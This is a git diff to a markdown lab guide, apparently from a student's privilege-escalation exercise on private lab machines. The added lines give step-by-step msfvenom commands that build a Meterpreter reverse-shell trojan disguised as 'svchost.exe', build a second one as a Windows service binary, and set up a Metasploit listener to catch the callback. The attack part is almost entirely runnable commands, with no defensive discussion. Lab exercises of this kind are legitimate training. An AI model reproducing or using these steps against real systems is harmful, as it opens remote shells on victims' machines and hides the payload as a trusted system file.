@@ -95,6 +95,7 @@ cd "C:\Users\champuser\Downloads\localpriv"
 ## On Kali
 ### Objective: Create malicious payloads (a malicious file - executable, web script, etc.) and listener.
 
+### Creating a RAT
 1. Open Command Prompt
 2. Check IP Address
 * Type:
@@ -106,10 +107,52 @@ ip -br addr
 
 
 * **I have 2 IPs I need to see which one can reach my Windows VM**
-* My Windows IP is **10.0.17.50**, the command is:
+* My Windows VM IP is **10.0.17.50**, the command is:
 ````
 ip route get 10.0.17.50
 ````
 
 * Output:
 <img width="391" height="93" alt="image" src="https://github.com/user-attachments/assets/0ab560d7-66fb-4ad8-88fe-c8386d5532c1" />
+
+3. Execute the RAT disguised as a normal executable
+* Type:
+````
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.25 LPORT=1023 -f exe > svchost.exe
+````
+
+## Malicious Windows Service
+### Objective: Create a RAT disguised as a malicious service.
+* Type:
+````
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=PORT -f exe-service > missing.exe
+````
+## Setup c2 Listener using Metasploit
+### On Kali, set up a Metasploit listener.
+1. Get the IP of the Kali workstations
+* Type:
+````
+msfconsole -q
+````
+* Then type the commands below:
+
+````
+use payload windows/meterpreter/reverse_tcp
+````
+
+````
+show options
+````
+
+````
+set LHOST IP_OF_KALI
+````
+
+````
+set LPORT PORT_OF_THE_RAT
+````
+
+````
+exploit -j
+````
+
